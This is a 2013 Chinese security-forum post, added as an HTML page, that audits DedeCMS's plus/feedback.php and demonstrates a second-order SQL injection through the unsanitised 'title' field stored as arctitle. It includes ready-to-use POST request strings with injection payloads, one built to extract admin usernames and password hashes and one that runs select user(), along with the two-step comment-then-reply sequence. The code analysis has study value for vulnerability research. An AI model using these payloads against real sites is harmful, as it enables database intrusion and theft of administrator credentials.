@@ -1,0 +1,201 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>DEDECMS 通杀鸡肋注入一枚</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>DEDECMS 通杀鸡肋注入一枚</h1>
+
+<div class="meta">
+
+作者：冰封
+
+<br>
+
+发布时间：2013-03-07 18:18:15
+
+<br>
+
+浏览：8246
+
+&nbsp;&nbsp;
+
+评论：71
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">DEDECMS 通杀鸡肋注入一枚</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2013-03-07 18:18:15</span>
+<span class="meta_comments"><a href="articles-22246.html#comments">71</a></span>
+                        <span class="meta_author"><a href="members-profile-5770.html" title="冰封" rel="author" class="article-meta-data"><i class="fa fa-user"></i>冰封</a></span>
+                        <span class="meta_eyes">8246</span>
+                        <span class="meta_thumbs_up">1</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">管理员帮忙搬下地方 只能发水区了<br>
+by:冰封<br>
+ps:转载请带上 请注意版权<br>
+看到标题你一定很疑惑 为什么通杀 有鸡肋呢？ 接下来看分析吧！<br>
+漏洞文件：/plus/feedback.php<div id="code0"><pre><code class="php">&nbsp; &nbsp; if($comtype == 'comments') //问题从这里开始<br>
+&nbsp; &nbsp; {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$arctitle = addslashes($title);//$title 是关键 没有初始化 addslashes转义了我们的$title 比如我们传入1' $arctitle=1\'<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $typeid = intval($typeid); //这些都是打酱油的<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $ischeck = intval($ischeck);//这些都是打酱油的<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $feedbacktype = preg_replace("#[^0-9a-z]#i", "", $feedbacktype);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if($msg!='') //$msg 如果不为空 继续往下走<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;{<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$inquery = "INSERT INTO `#@__feedback`(`aid`,`typeid`,`username`,`arctitle`,`ip`,`ischeck`,`dtime`, `mid`,`bad`,`good`,`ftype`,`face`,`msg`)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; VALUES ('$aid','$typeid','$username','$arctitle','$ip','$ischeck','$dtime', '{$cfg_ml-&gt;M_ID}','0','0','$feedbacktype','$face','$msg'); "; //$arctitle 被带入到 $inquery 这个sql 语句中 我们来看看效果</code></pre></div><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1303/13030717584d463777b66bf605.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1303/13030717584d463777b66bf605.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<br>
+//不拦截去数据库里面看看<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1303/1303071759a8a5561c8353eafb.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1303/1303071759a8a5561c8353eafb.png" class="size-full visible animated" width="480px"></a></div><br>
+继续看代码往下走<div id="code1"><pre><code class="php">$rs = $dsql-&gt;ExecuteNoneQuery($inquery); //ExecuteNoneQuery发送sql 语句<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;//思考 既然$inquery insert 到数据库后$arctitle 的值没有被转义 我们应该想办法利用啊 继续往下看<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;if(!$rs) //这些都是打酱油的<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;{<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; ShowMsg(' 发表评论错误! ', '-1');<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; <br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; exit();<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;}<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}<br>
+&nbsp; &nbsp; }<br>
+&nbsp; &nbsp; //引用回复<br>
+&nbsp; &nbsp; elseif ($comtype == 'reply') //第二个关键<br>
+&nbsp; &nbsp; {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$row = $dsql-&gt;GetOne("SELECT * FROM `#@__feedback` WHERE id ='$fid'");//看这sql 语句<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;//SELECT * FROM `#@__feedback` WHERE id ='$fid' 查询的不就是我们刚刚insert的表么 $fid是get传过来的 </code></pre></div><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1303/1303071801ad825c388b3045c2.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1303/1303071801ad825c388b3045c2.png" class="size-full visible animated" width="480px"></a></div><br>
+往下看<div id="code2"><pre><code class="php">$arctitle = $row['arctitle']; //看到这里你激动了么 直接取数据库里面arctitle 字段的值给$arctitle 看看$arctitle 被带入到哪里了<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$aid =$row['aid'];//这些都是打酱油的<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$msg = $quotemsg.$msg;//这些都是打酱油的<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$msg = HtmlReplace($msg, 2);//这些都是打酱油的<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$inquery = "INSERT INTO `#@__feedback`(`aid`,`typeid`,`username`,`arctitle`,`ip`,`ischeck`,`dtime`,`mid`,`bad`,`good`,`ftype`,`face`,`msg`)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; VALUES ('$aid','$typeid','$username','$arctitle','$ip','$ischeck','$dtime','{$cfg_ml-&gt;M_ID}','0','0','$feedbacktype','$face','$msg')";<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;//$arctitle 被带入到&nbsp;&nbsp;$inquery 这里 我们构建下语句 echo $inquery 看看</code></pre></div><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1303/13030718030654bc6dac84065b.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1303/13030718030654bc6dac84065b.png" class="size-full visible animated" width="480px"></a></div><div id="code3"><pre><code class="php">$dsql-&gt;ExecuteNoneQuery($inquery);//这里用ExecuteNoneQuery发送sql 语句 我们看看这个函数吧<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;/*<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;* //执行一个不返回结果的SQL语句，如update,delete,insert等<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;function ExecuteNoneQuery($sql=''){...}<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;* 不返回结果的 没办发报错 我们只能构建其他的exp了<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;* 想法1：<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;* 我们在第一次insert的时候构建$arctitle=1,@`'`,1,1,1,1,1,1,1,(SELECT concat(uname,0x5f,pwd,0x5f) FROM `%23@__admin` limit 0,1)),(1,1,1,'1<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;* http://localhost/dede/uploads/plus/feedback.php<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;* post<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;* action=send&amp;comtype=comments&amp;aid=16&amp;isconfirm=yes&amp;feedbacktype=feedback&amp;face=1&amp;msg=33333&amp;notuser=1&amp;validate=gram&amp;typeid=12&amp;title=1,@`'`,1,1,1,1,1,1,1,(SELECT concat(uname,0x5f,pwd,0x5f) FROM `%23@__admin` limit 0,1)),(1,1,1,'1<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;* <br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;* 然后 在取出的时候 第2条sql 语句应该就变成了：<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;* INSERT INTO `#@__feedback`(`aid`,`typeid`,`username`,`arctitle`,`ip`,`ischeck`,`dtime`,`mid`,`bad`,`good`,`ftype`,`face`,`msg`) VALUES ('16','0','游客 ','1,@`'`,1,1,1,1,1,1,1,(SELECT concat(uname,0x5f,pwd,0x5f) FROM `%23@__admin` limit 0,1)),(1,1,1,'1','127.0.0.1','1','1362649019','0','0','0','feedback','0','')<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;* <br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;* 我们测试下<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;*/</code></pre></div><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1303/1303071804b3cb68e358ff9756.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1303/1303071804b3cb68e358ff9756.png" class="size-full visible animated" width="480px"></a></div><br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1303/1303071805d270728a1e55ee03.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1303/1303071805d270728a1e55ee03.png" class="size-full visible animated" width="480px"></a></div><div id="code4"><pre><code>/* 本次审计到这里结束了 最后给出的exp是 只能select user() 大牛们可以开拓思维想想 有没别的招<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;* 第一次post的语句<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;* http://localhost/dede/uploads/plus/feedback.php<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;* post<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;* action=send&amp;comtype=comments&amp;aid=13&amp;isconfirm=yes&amp;feedbacktype=feedback&amp;face=1&amp;msg=22222&amp;notuser=1&amp;validate=gram&amp;typeid=12&amp;title=',@`'`,1,1,1,1,1,1,1,(SELECT user())),(1,<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;* 第2次post的语句 //aid 要和上面的一样 fid 前面有说<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;*&nbsp;&nbsp;http://localhost/dede/uploads/plus/feedback.php<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;* action=send&amp;comtype=reply&amp;aid=13&amp;isconfirm=yes&amp;feedbacktype=feedback&amp;validate=upse&amp;fid=9<br>
+*/</code></pre></div>附上一张成功 select user() 的图<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1303/13030718095d387291f056c2e4.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1303/13030718095d387291f056c2e4.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+灵感来自于phpcms v9 短消息回复漏洞 某牛发分析的</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Web-articles.html">Web安全</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/57/70_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-5770.html"><span>冰封</span></a><span class="posts">35篇文章</span><span class="posts">787篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
